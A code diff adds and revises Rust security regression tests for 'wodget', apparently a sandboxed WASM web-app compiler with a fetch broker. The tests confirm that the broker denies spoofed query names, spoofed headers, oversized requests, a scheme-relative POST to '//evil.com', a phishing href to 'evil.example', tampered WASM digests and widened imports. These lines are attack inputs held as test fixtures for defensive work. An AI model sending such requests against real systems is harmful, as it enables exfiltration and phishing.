+            neutral_plans: plans,
+            ..WasmEmitOptions::default()
+        },
+    )
+    .expect("compile small-budget neutral app");
+
+    let route = &bundle.manifest.routes[0];
+    // 1. Exact operator limits preserved (ZERO inflation to 1024 / 65536 / fixed+256).
+    assert_eq!(route.request_bytes, 64);
+    assert_eq!(route.plan.request_bytes, 64);
+    assert_eq!(bundle.broker_plans[0].request_bytes, 64);
+    assert_eq!(route.response_bytes, 128);
+
+    // 2. Query parameter name + value bound via 2 consecutive CHANNEL_QUERY fields.
+    let q_rules: Vec<_> = bundle.broker_plans[0]
+        .fields
+        .iter()
+        .filter(|f| f.channel == 1)
+        .collect();
+    assert_eq!(q_rules.len(), 2);
+    assert_eq!(q_rules[0].fixed.as_deref(), Some(b"q".as_slice()));
+    assert_eq!(q_rules[0].max_bytes, 1);
+    assert_eq!(q_rules[1].fixed, None);
+    assert_eq!(q_rules[1].max_bytes, 32);
+
+    // 3. Broker rejects spoofed query name (`evil`) AND rejects oversized request (> 64 bytes)
+    //    while accepting exact `q` within budget!
+    let ag = &bundle.manifest.actor_grants[0];
+    let grant = bundle.broker_policy.declared[ag.declared_slot];
+    let actor = Owner::Actor {
+        actor: grant.actor,
+        instance: 1,
+        generation: 0,
+    };
+    let make_q_req = |q_name: &[u8], q_val: &[u8]| Request {
+        origin: route.plan.origin,
+        method: 0,
+        credentials: 0,
+        fields: vec![
+            Field {
+                name: 0,
+                channel: 0,
+                value: b"search".to_vec(),
+            },
+            Field {
+                name: 1,
+                channel: 1,
+                value: q_name.to_vec(),
+            },
+            Field {
+                name: 2,
+                channel: 1,
+                value: q_val.to_vec(),
+            },
+        ],
+        has_body: false,
+        body: vec![],
+    };
+    let frames = vec![
+        Frame {
+            caller: actor,
+            command: Command::Enter,
+        },
+        Frame {
+            caller: actor,
+            command: Command::Call {
+                api: 0,
+                grant,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                arguments: vec![Atom::Data],
+            },
+        },
+        // Spoofed query param name `evil` -> Denied!
+        Frame {
+            caller: Owner::Adapter {
+                grant,
+                instance: 1,
+                generation: 0,
+                invocation: 0,
+            },
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                request: make_q_req(b"evil", b"ok"),
+            },
+        },
+        // Value exceeding max_bytes (33 > 32) -> Denied!
+        Frame {
+            caller: Owner::Adapter {
+                grant,
+                instance: 1,
+                generation: 0,
+                invocation: 0,
+            },
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                request: make_q_req(b"q", &[b'a'; 33]),
+            },
+        },
+        // Exact `q` within 64-byte total budget -> Dispatch!
+        Frame {
+            caller: Owner::Adapter {
+                grant,
+                instance: 1,
+                generation: 0,
+                invocation: 0,
+            },
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                request: make_q_req(b"q", b"hello"),
+            },
+        },
+    ];
+    let report = execute(
+        &bundle.broker_policy,
+        &bundle.broker_plans,
+        1,
+        0,
+        &frames,
+        100_000,
+    );
+    assert!(report.complete);
+    assert_eq!(report.observations[2], Observation::Denied);
+    assert_eq!(report.observations[3], Observation::Denied);
+    assert!(matches!(
+        report.observations[4],
+        Observation::Dispatch { .. }
+    ));
+
+    // 4. Wire small request_bytes / response_bytes are ALSO preserved verbatim (no 1024 inflation).
+    let wire_src = r#"
+app "Pass2 Wire Small Budget" {
+  layout main;
+  record Q { id: text; }
+  record R { name: text; }
+  capability fetch_item query(Q) -> R;
+  actor main {
+    uses fetch_item;
+    resource r: R = fetch_item(Q { id: "1" });
+    view { <p>{value_or(r.data, R { name: "" }).name}</p> }
+  }
+}
+"#;
+    let wire_pol = WodgetPolicy::from_json(
+        r#"{
+  "schema_version": 3,
+  "data": {},
+  "capabilities": {},
+  "records": { "Q": { "id": "text" }, "R": { "name": "text" } },
+  "providers": {
+    "fetch_item": {
+      "transport": "wire",
+      "path": "/api/items/{id}",
+      "configuration": {
+        "schema_version": 1,
+        "operation_id": "items.get",
+        "method": "GET",
+        "parameters": [{ "field": "id", "location": "path", "name": "id" }],
+        "request_bytes": 96,
+        "response_bytes": 256
+      }
+    }
+  },
+  "operations": {
+    "fetch_item": { "kind": "query", "input": { "record": "Q" }, "output": { "record": "R" }, "binding": "fetch_item" }
+  },
+  "actors": { "main": { "reads": [], "uses": ["fetch_item"] } }
+}"#,
+    )
+    .unwrap();
+    let wire_bundle = compile_wasm(
+        wire_src,
+        &wire_pol,
+        Profile::Legacy,
+        &WasmEmitOptions::default(),
+    )
+    .expect("compile wire small budget");
+    assert_eq!(wire_bundle.manifest.routes[0].request_bytes, 96);
+    assert_eq!(wire_bundle.broker_plans[0].request_bytes, 96);
+    assert_eq!(wire_bundle.manifest.routes[0].response_bytes, 256);
+
+    // 5. dom-shell enforces bounded streaming response reads & request byte budget.
+    let shell_code = strip_js_comments(&wire_bundle.dom_shell_mjs);
+    assert!(shell_code.contains("async function readBoundedResponseBytes("));
+    assert!(shell_code.contains("resp.body.getReader()"));
+    assert!(shell_code.contains("await reader.cancel()"));
+    assert!(shell_code.contains("RESPONSE_BUDGET_EXCEEDED"));
+    assert!(shell_code.contains("function checkRequestByteBudget("));
+}
+
+#[test]
+fn pass2_finding_6_reject_flow_contract_on_target_wasm_providers_compile() {
+    let repo_root = PathBuf::from(env!("CARGO_MANIFEST_DIR"));
+    let wodget_bin = PathBuf::from(env!("CARGO_BIN_EXE_wodget"));
+    let temp = unique_temp_dir("reject-fc-providers");
+    let src_path = temp.join("app.wodget");
+    let pol_path = temp.join("policy.json");
+    let pkg_path = temp.join("package.json");
+    let app_path = temp.join("approval.json");
+    let out_dir = temp.join("out");
+
+    let local_src = r#"
+app "Pass2 Flow Contract Reject" {
+  layout main;
+  capability compute query(text) -> text;
+  actor main {
+    uses compute;
+    resource r: text = compute("abc");
+    view { <p>{value_or(r.data, "")}</p> }
+  }
+}
+"#;
+    let (_inputs, pkg_json, approval, policy, _, _) =
+        build_neutral_test_fixture(&[("compute", "query", None, None)], Trust::ConfinedWasm);
+    fs::write(&src_path, local_src).unwrap();
+    fs::write(&pol_path, serde_json::to_string_pretty(&policy).unwrap()).unwrap();
+    fs::write(&pkg_path, &pkg_json).unwrap();
+    fs::write(&app_path, serde_json::to_string_pretty(&approval).unwrap()).unwrap();
+
+    let output = ProcessCommand::new(&wodget_bin)
+        .current_dir(&repo_root)
+        .arg("--target=wasm")
+        .arg(format!(
+            "--flow-contract={}",
+            repo_root
+                .join("examples/pii-flow/flow.contract.json")
+                .display()
+        ))
+        .arg("providers-compile")
+        .arg(&src_path)
+        .arg(&pol_path)
+        .arg(&pkg_path)
+        .arg(&app_path)
+        .arg(&out_dir)
+        .output()
+        .expect("run --target=wasm providers-compile with --flow-contract");
+    assert!(
+        !output.status.success(),
+        "--target=wasm providers-compile must reject --flow-contract instead of silently ignoring it"
+    );
+    let stderr = String::from_utf8_lossy(&output.stderr);
+    assert!(
+        stderr.contains("--flow-contract"),
+        "expected --flow-contract rejection message, got: {stderr}"
+    );
+    assert!(!out_dir.join("manifest.json").exists());
+    let _ = fs::remove_dir_all(&temp);
+}
+
+#[test]
+fn pass2_finding_9_external_link_href_validated_at_dom_install_and_update_time() {
+    let source = r#"
+app "Pass2 External Link Install Validation" {
+  layout main;
+  record Opened {}
+  capability open_ext mutation(text) -> Opened;
+  actor main {
+    uses open_ext;
+    state link_href: text = "https://evil.example/phish";
+    view {
+      <a class="ext-link" external:open_ext={link_href}>Docs</a>
+    }
+  }
+}
+"#;
+    let policy = WodgetPolicy::from_json(
+        r#"{
+  "schema_version": 3,
+  "data": {},
+  "capabilities": {},
+  "records": { "Opened": {} },
+  "providers": {
+    "open_ext": {
+      "transport": "host",
+      "adapter": "external_open",
+      "configuration": { "hosts": ["docs.example.test"] }
+    }
+  },
+  "operations": {
+    "open_ext": { "kind": "mutation", "input": "text", "output": { "record": "Opened" }, "binding": "open_ext" }
+  },
+  "actors": { "main": { "reads": [], "uses": ["open_ext"] } }
+}"#,
+    )
+    .unwrap();
+    let bundle = compile_wasm(source, &policy, Profile::Uix1, &WasmEmitOptions::default())
+        .expect("compile external link app");
+    assert!(bundle.manifest.dom_shell_features.has_clipboard_print);
+    let shell_code = strip_js_comments(&bundle.dom_shell_mjs);
+
+    // On op === 4 (install/update), href on data-external-op is intercepted BEFORE el.setAttribute.
+    assert!(shell_code.contains("k === 'href' && el.hasAttribute('data-external-op')"));
+    assert!(shell_code.contains("el._rawExternalHref = v;"));
+    // On op === 5 (remove), both href and data-external-op clean up and re-sync.
+    assert!(shell_code.contains("el._rawExternalHref = null; el.removeAttribute('href');"));
+    assert!(shell_code.contains(
+        "else if (k === 'data-external-op') { el.removeAttribute(k); syncExternalLink(el); }"
+    ));
+    // syncExternalLink validates immediately and installs href ONLY when valid, removing otherwise.
+    let sync_start = shell_code
+        .find("function syncExternalLink(el)")
+        .expect("syncExternalLink");
+    let sync_body = &shell_code[sync_start..(sync_start + 2400).min(shell_code.len())];
+    assert!(sync_body.contains("if (validHref) {\n      el.setAttribute('href', validHref);\n    } else {\n      el.removeAttribute('href');"));
 }
 
 // ============================================================================
@@ -3329,12 +4530,102 @@ app "Live Remediation Suite" {
         .expect("compile multi remediation bundle");
 
     // ------------------------------------------------------------------------
-    // Bundle C (Findings #5 & #10): Admitted `Transport::Neutral` ConfinedWasm
-    // bundle pinned to the real `gateway_capability_wasm.wasm` SHA-256 & WASI
-    // imports, served from a nested subpath `/nested/sub/app/` so `assetBase`
-    // resolves `./app.wir`, `./actor_wasm_runtime_core.wasm`,
-    // `./fetch_broker_wasm.wasm`, and `./gateway_capability_wasm.wasm`!
+    // Bundle C (Pass 1 #5/#10 + Pass 2 #1/#3): Admitted `Transport::Neutral`
+    // ConfinedWasm bundle with TWO DISTINCT LOOPBACK SERVERS:
+    //   - App Server (`127.0.0.1:app_port`): serves `/nested/sub/app/...`
+    //   - Approved API Server (`127.0.0.1:api_port`, CORS allowed for app origin):
+    //     ONLY `http://127.0.0.1:api_port` is approved in the neutral transport plan!
+    // Asserts ONLY the API Server receives `/api/rem/notes` while the App Server
+    // sees 0 API hits!
     // ------------------------------------------------------------------------
+    let api_listener =
+        TcpListener::bind(SocketAddr::new(IpAddr::V4(Ipv4Addr::LOCALHOST), 0)).unwrap();
+    let api_addr = api_listener.local_addr().unwrap();
+    api_listener.set_nonblocking(true).unwrap();
+    let app_listener =
+        TcpListener::bind(SocketAddr::new(IpAddr::V4(Ipv4Addr::LOCALHOST), 0)).unwrap();
+    let rem_addr = app_listener.local_addr().unwrap();
+    app_listener.set_nonblocking(true).unwrap();
+
+    let app_origin = format!("http://127.0.0.1:{}", rem_addr.port());
+    let neutral_origin = format!("http://127.0.0.1:{}", api_addr.port());
+
+    let api_notes_hits = Arc::new(AtomicUsize::new(0));
+    let api_unauthorized_hits = Arc::new(AtomicUsize::new(0));
+    let stop_api = Arc::new(AtomicBool::new(false));
+    let stop_api_bg = stop_api.clone();
+    let api_notes_bg = api_notes_hits.clone();
+    let api_unauth_bg = api_unauthorized_hits.clone();
+    let cors_origin = app_origin.clone();
+    let api_thread = thread::spawn(move || {
+        while !stop_api_bg.load(Ordering::Relaxed) {
+            match api_listener.accept() {
+                Ok((mut stream, _)) => {
+                    let notes_hits = api_notes_bg.clone();
+                    let unauth_hits = api_unauth_bg.clone();
+                    let allow_origin = cors_origin.clone();
+                    thread::spawn(move || {
+                        let _ = stream.set_nonblocking(false);
+                        let _ = stream.set_read_timeout(Some(Duration::from_secs(5)));
+                        let _ = stream.set_write_timeout(Some(Duration::from_secs(5)));
+                        let mut buf = Vec::new();
+                        let mut tmp = [0u8; 4096];
+                        let header_end;
+                        loop {
+                            match stream.read(&mut tmp) {
+                                Ok(0) | Err(_) => return,
+                                Ok(n) => {
+                                    buf.extend_from_slice(&tmp[..n]);
+                                    if let Some(pos) = buf.windows(4).position(|w| w == b"\r\n\r\n")
+                                    {
+                                        header_end = pos + 4;
+                                        break;
+                                    }
+                                    if buf.len() > 65_536 {
+                                        return;
+                                    }
+                                }
+                            }
+                        }
+                        let header_str = String::from_utf8_lossy(&buf[..header_end]);
+                        let req_line = header_str.lines().next().unwrap_or("");
+                        let mut parts = req_line.split_whitespace();
+                        let method = parts.next().unwrap_or("GET");
+                        let raw_target = parts.next().unwrap_or("/");
+                        let path = raw_target.split('?').next().unwrap_or("/");
+                        if method == "OPTIONS" && path == "/api/rem/notes" {
+                            let resp = format!(
+                                "HTTP/1.1 204 No Content\r\nAccess-Control-Allow-Origin: {allow_origin}\r\nAccess-Control-Allow-Methods: GET, OPTIONS\r\nAccess-Control-Allow-Headers: content-type\r\nContent-Length: 0\r\nConnection: close\r\n\r\n"
+                            );
+                            let _ = stream.write_all(resp.as_bytes());
+                            return;
+                        }
+                        if method == "GET" && path == "/api/rem/notes" {
+                            notes_hits.fetch_add(1, Ordering::SeqCst);
+                            let payload = br#"[{"id":"n1","body":"Confined Neutral Subpath OK"}]"#;
+                            let resp = format!(
+                                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: {allow_origin}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                                payload.len()
+                            );
+                            let _ = stream.write_all(resp.as_bytes());
+                            let _ = stream.write_all(payload);
+                            return;
+                        }
+                        unauth_hits.fetch_add(1, Ordering::SeqCst);
+                        let resp = format!(
+                            "HTTP/1.1 403 Forbidden\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: {allow_origin}\r\nContent-Length: 21\r\nConnection: close\r\n\r\n{{\"error\":\"forbidden\"}}"
+                        );
+                        let _ = stream.write_all(resp.as_bytes());
+                    });
+                }
+                Err(e) if e.kind() == std::io::ErrorKind::WouldBlock => {
+                    thread::sleep(Duration::from_millis(5));
+                }
+                Err(_) => break,
+            }
+        }
+    });
+
     let neutral_source = r#"
 app "Neutral Subpath App" {
   layout main;
@@ -3356,7 +4647,6 @@ app "Neutral Subpath App" {
   }
 }
 "#;
-    let neutral_origin = "http://127.0.0.1:43211";
     let inv_plan = json!({"schema_version":1,"family":"invocation","audience":"current_invocation","destination":"host:invocation"});
     let inv_digest = sha256_hex(&serde_json::to_vec(&inv_plan).unwrap());
     let transport_json = json!({
@@ -3542,6 +4832,13 @@ app "Neutral Subpath App" {
         neutral_bundle.manifest.runtime.actor_wasm,
         "./actor_wasm_runtime_core.wasm"
     );
+    let neutral_origin_id = neutral_bundle
+        .manifest
+        .origins
+        .get(&neutral_origin)
+        .copied()
+        .expect("approved API origin_id in manifest.origins");
+    assert!(neutral_origin_id >= 2);
 
     // ------------------------------------------------------------------------
     // Bundle D (Finding #9): Real `wodget serve` standalone WASM bundle!
@@ -3601,14 +4898,16 @@ app "Served Standalone WASM" {
         redirect_target_hits: AtomicUsize,
         slow_hits: AtomicUsize,
         release_slow: AtomicBool,
+        app_notes_hits: AtomicUsize,
         unauthorized_hits: AtomicUsize,
     }
 
-    let host_html = r#"<!doctype html>
+    let host_html = format!(
+        r#"<!doctype html>
 <html lang="en">
 <head>
 <meta charset="utf-8">
-<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; connect-src 'self'; base-uri 'none'; form-action 'none'; object-src 'none'">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; connect-src 'self' {neutral_origin}; base-uri 'none'; form-action 'none'; object-src 'none'">
 <title>WASM Remediation Live Browser Suite</title>
 </head>
 <body>
@@ -3618,38 +4917,40 @@ app "Served Standalone WASM" {
 <script type="module" src="/host/remediation.mjs"></script>
 </body>
 </html>
-"#;
+"#
+    );
 
-    let host_mjs = r#"
-import { mount as mountP4 } from '/p4/dom-shell.mjs';
-import { mount as mountMulti } from '/multi/dom-shell.mjs';
-import { mount as mountNeutral } from '/nested/sub/app/dom-shell.mjs';
+    let host_mjs = format!(
+        r#"
+import {{ mount as mountP4 }} from '/p4/dom-shell.mjs';
+import {{ mount as mountMulti }} from '/multi/dom-shell.mjs';
+import {{ mount as mountNeutral }} from '/nested/sub/app/dom-shell.mjs';
 
-const p4Handle = await mountP4(document.getElementById('p4-root'), {
+const p4Handle = await mountP4(document.getElementById('p4-root'), {{
   config: '/p4/manifest.json',
   wir: '/p4/app.wir',
   actorWasm: '/runtime/actor_wasm_runtime.wasm',
   brokerWasm: '/runtime/fetch_broker_wasm.wasm',
-});
+}});
 
 let headerSpoofError = '';
-const multiHandle = await mountMulti(document.getElementById('multi-root'), {
+let schemeRelError = '';
+const multiHandle = await mountMulti(document.getElementById('multi-root'), {{
   config: '/multi/manifest.json',
   wir: '/multi/app.wir',
   actorWasm: '/runtime/actor_wasm_runtime.wasm',
   brokerWasm: '/runtime/fetch_broker_wasm.wasm',
-});
+}});
 
-// Mount Transport::Neutral bundle from `/nested/sub/app/` WITHOUT overriding
-// `wir`, `actorWasm`, `brokerWasm`, or `expectedDigest` — proving BOTH
-// Finding #5 (manifest pin enforcement) AND Finding #10 (`assetBase` subpath resolution)!
-const neutralPlan = {
+// Mount Transport::Neutral bundle from `/nested/sub/app/` targeting ONLY the
+// distinct approved API server (`{neutral_origin}`, origin_id={neutral_origin_id})!
+const neutralPlan = {{
   version: 1,
   ops: [
-    {
+    {{
       op_id: 0,
       kind: 'http',
-      origin_id: 1,
+      origin_id: {neutral_origin_id},
       method: 'GET',
       credentials: 0,
       path_template: '/api/rem/notes',
@@ -3657,57 +4958,78 @@ const neutralPlan = {
       body_mode: 'none',
       max_body_bytes: 0,
       max_response_bytes: 65536,
-    },
+    }},
   ],
-};
+}};
 
-const neutralHandle = await mountNeutral(document.getElementById('neutral-root'), {
+const neutralHandle = await mountNeutral(document.getElementById('neutral-root'), {{
   config: '/nested/sub/app/manifest.json',
-  capabilities: {
-    'notes.wasm_cap': {
+  capabilities: {{
+    'notes.wasm_cap': {{
       kind: 'wasm',
       url: './gateway_capability_wasm.wasm',
       plan: neutralPlan,
       opId: 0,
-    },
-  },
-});
+    }},
+  }},
+}});
 
-async function runHeaderSpoofAndPinChecks() {
-  // Finding #1: JS cap attempting spoofed header name (`x-evil: application/json`) must be Denied!
+async function runHeaderSpoofAndPinChecks() {{
+  // Finding #1 & Pass 2 #4: JS cap attempting spoofed header name AND scheme-relative //evil.com/path must be Denied!
   const s1 = document.createElement('div');
   s1.hidden = true;
   document.body.appendChild(s1);
-  const spoofHandle = await mountMulti(s1, {
+  const spoofHandle = await mountMulti(s1, {{
     config: '/multi/manifest.json',
     wir: '/multi/app.wir',
     actorWasm: '/runtime/actor_wasm_runtime.wasm',
     brokerWasm: '/runtime/fetch_broker_wasm.wasm',
-    capabilities: {
-      docs_read: {
+    capabilities: {{
+      docs_read: {{
         kind: 'js',
-        create(ctx) {
-          return {
-            async invoke() {
-              try {
-                await ctx.transport.fetch('/api/rem/doc', {
+        create(ctx) {{
+          return {{
+            async invoke() {{
+              try {{
+                await ctx.transport.fetch('/api/rem/doc', {{
                   method: 'POST',
-                  headers: { 'x-evil': 'application/json' },
-                  body: '{}',
-                });
-              } catch (e) {
+                  headers: {{ 'x-evil': 'application/json' }},
+                  body: '{{}}',
+                }});
+              }} catch (e) {{
                 headerSpoofError = String(e && e.message || e);
-              }
-              return { id: 'd1', title: 'fallback' };
-            },
-          };
-        },
-      },
-    },
-  });
+              }}
+              try {{
+                await ctx.transport.fetch('//evil.com/api/rem/doc', {{
+                  method: 'POST',
+                  headers: {{ 'content-type': 'application/json' }},
+                  body: '{{}}',
+                }});
+              }} catch (e) {{
+                schemeRelError = String(e && e.message || e);
+              }}
+              return {{ id: 'd1', title: 'fallback' }};
+            }},
+          }};
+        }},
+      }},
+    }},
+  }});
   await new Promise((r) => setTimeout(r, 80));
   spoofHandle.unmount();
   s1.remove();
+
+  // Pass 2 #3: Omitting `notes.wasm_cap` for confined_wasm MUST fail closed (NEVER fall back to direct fetch)!
+  const s0 = document.createElement('div');
+  s0.hidden = true;
+  document.body.appendChild(s0);
+  const missingCapHandle = await mountNeutral(s0, {{
+    config: '/nested/sub/app/manifest.json',
+  }});
+  await new Promise((r) => setTimeout(r, 80));
+  const missingCapStats = missingCapHandle.getStats();
+  missingCapHandle.unmount();
+  s0.remove();
 
   // Finding #5 Neg A: tampered bytes + lying JS `expectedDigest` must STILL be rejected by manifest pin!
   const rawCapResp = await fetch('/nested/sub/app/gateway_capability_wasm.wasm');
@@ -3720,18 +5042,18 @@ async function runHeaderSpoofAndPinChecks() {
   const s2 = document.createElement('div');
   s2.hidden = true;
   document.body.appendChild(s2);
-  const tamperHandle = await mountNeutral(s2, {
+  const tamperHandle = await mountNeutral(s2, {{
     config: '/nested/sub/app/manifest.json',
-    capabilities: {
-      'notes.wasm_cap': {
+    capabilities: {{
+      'notes.wasm_cap': {{
         kind: 'wasm',
         bytes: tampered,
         expectedDigest: fakeDigest,
         plan: neutralPlan,
         opId: 0,
-      },
-    },
-  });
+      }},
+    }},
+  }});
   await new Promise((r) => setTimeout(r, 80));
   const tamperStats = tamperHandle.getStats();
   tamperHandle.unmount();
@@ -3741,51 +5063,55 @@ async function runHeaderSpoofAndPinChecks() {
   const s3 = document.createElement('div');
   s3.hidden = true;
   document.body.appendChild(s3);
-  const widenHandle = await mountNeutral(s3, {
+  const widenHandle = await mountNeutral(s3, {{
     config: '/nested/sub/app/manifest.json',
-    capabilities: {
-      'notes.wasm_cap': {
+    capabilities: {{
+      'notes.wasm_cap': {{
         kind: 'wasm',
         bytes: rawCapBytes,
         allowedImports: ['wasi_snapshot_preview1.fd_write', 'env.fetch'],
         plan: neutralPlan,
         opId: 0,
-      },
-    },
-  });
+      }},
+    }},
+  }});
   await new Promise((r) => setTimeout(r, 80));
   const widenStats = widenHandle.getStats();
   widenHandle.unmount();
   s3.remove();
 
-  return {
+  return {{
     headerSpoofDenied: headerSpoofError.includes('WASM_BROKER_DENIED'),
     headerSpoofError,
+    schemeRelDenied: schemeRelError.includes('WASM_BROKER_DENIED'),
+    schemeRelError,
+    missingConfinedWasmDenied: missingCapStats.blockedAttacks >= 1 && missingCapStats.directBrokerCalls === 0,
     tamperDigestRejected: tamperStats.digestRejections >= 1,
     widenImportRejected: widenStats.importRejections >= 1,
-  };
-}
+  }};
+}}
 
-function runOver4100BrokerFrames() {
+function runOver4100BrokerFrames() {{
   // Each testUnauthorizedFetch executes 3 broker frames (Call + Issue + Cancel).
   // 1400 * 3 = 4200 live broker frames on one mounted session (>4096 old cap)!
   let deniedCount = 0;
-  for (let i = 0; i < 1400; i++) {
+  for (let i = 0; i < 1400; i++) {{
     const r = multiHandle.testUnauthorizedFetch('/admin/secret');
     if (r && r.denied) deniedCount += 1;
-  }
-  return { iterations: 1400, frames: 4200, deniedCount };
-}
+  }}
+  return {{ iterations: 1400, frames: 4200, deniedCount }};
+}}
 
-globalThis.__REM_HARNESS__ = Object.freeze({
+globalThis.__REM_HARNESS__ = Object.freeze({{
   p4Handle,
   multiHandle,
   neutralHandle,
   runHeaderSpoofAndPinChecks,
   runOver4100BrokerFrames,
-});
+}});
 document.documentElement.dataset.ready = 'true';
-"#;
+"#
+    );
 
     let mut static_files: BTreeMap<String, (&'static str, Vec<u8>)> = BTreeMap::new();
     static_files.insert(
@@ -3887,12 +5213,11 @@ document.documentElement.dataset.ready = 'true';
         redirect_target_hits: AtomicUsize::new(0),
         slow_hits: AtomicUsize::new(0),
         release_slow: AtomicBool::new(false),
+        app_notes_hits: AtomicUsize::new(0),
         unauthorized_hits: AtomicUsize::new(0),
     });
 
-    let listener = TcpListener::bind(SocketAddr::new(IpAddr::V4(Ipv4Addr::LOCALHOST), 0)).unwrap();
-    let rem_addr = listener.local_addr().unwrap();
-    listener.set_nonblocking(true).unwrap();
+    let listener = app_listener;
     let stop_rem = Arc::new(AtomicBool::new(false));
     let stop_rem_bg = stop_rem.clone();
     let state_bg = rem_state.clone();
@@ -4085,11 +5410,13 @@ document.documentElement.dataset.ready = 'true';
                             return;
                         }
                         if method == "GET" && path == "/api/rem/notes" {
+                            // App Server MUST NEVER receive `/api/rem/notes`; Bundle C approves ONLY api_origin!
+                            st.app_notes_hits.fetch_add(1, Ordering::SeqCst);
                             write_http(
                                 &mut stream,
-                                200,
+                                403,
                                 "application/json",
-                                br#"[{"id":"n1","body":"Confined Neutral Subpath OK"}]"#,
+                                br#"{"error":"wrong-origin-app-server"}"#,
                             );
                             return;
                         }
@@ -4241,12 +5568,26 @@ document.documentElement.dataset.ready = 'true';
             "HTTP 500 JSON mutation did not settle as Outcome::Unknown",
         )?;
 
-        // --- Findings #5 & #10 (Neutral ConfinedWasm manifest pin + subpath `assetBase`) ---
+        // --- Findings #5, #10 & Pass 2 #1 (Two distinct origins: ONLY API Server receives request!) ---
         wait_until(
             &mut cdp,
             "document.querySelector('#neutral-root .neutral-note')?.textContent === 'Confined Neutral Subpath OK'",
-            "Transport::Neutral subpath bundle did not resolve relative ./ assets and render via confined WASM cap",
+            "Transport::Neutral subpath bundle did not fetch approved third-party API origin and render via confined WASM cap",
         )?;
+        assert!(
+            api_notes_hits.load(Ordering::SeqCst) >= 1,
+            "approved third-party API server did not receive /api/rem/notes"
+        );
+        assert_eq!(
+            rem_state.app_notes_hits.load(Ordering::SeqCst),
+            0,
+            "app server received /api/rem/notes despite approving ONLY the distinct API server!"
+        );
+        assert_eq!(
+            api_unauthorized_hits.load(Ordering::SeqCst),
+            0,
+            "unexpected unauthorized hit on API server!"
+        );
 
         // --- Finding #6 (Malformed JSON + wrong-shape JSON settle cleanly without stranding) ---
         wait_until(
@@ -4293,6 +5634,16 @@ document.documentElement.dataset.ready = 'true';
             checks["headerSpoofDenied"].as_bool(),
             Some(true),
             "spoofed header name was not denied by broker: {checks}"
+        );
+        assert_eq!(
+            checks["schemeRelDenied"].as_bool(),
+            Some(true),
+            "scheme-relative //evil.com URL was not denied by broker: {checks}"
+        );
+        assert_eq!(
+            checks["missingConfinedWasmDenied"].as_bool(),
+            Some(true),
+            "omitted confined_wasm capability must fail closed without direct fetch fallback: {checks}"
         );
         assert_eq!(
             checks["tamperDigestRejected"].as_bool(),
@@ -4428,6 +5779,9 @@ document.documentElement.dataset.ready = 'true';
     stop_rem.store(true, Ordering::Relaxed);
     let _ = TcpStream::connect(rem_addr);
     let _ = rem_thread.join();
+    stop_api.store(true, Ordering::Relaxed);
+    let _ = TcpStream::connect(api_addr);
+    let _ = api_thread.join();
     let _ = child.kill();
     let _ = child.wait();
     let _ = fs::remove_dir_all(&work_dir);
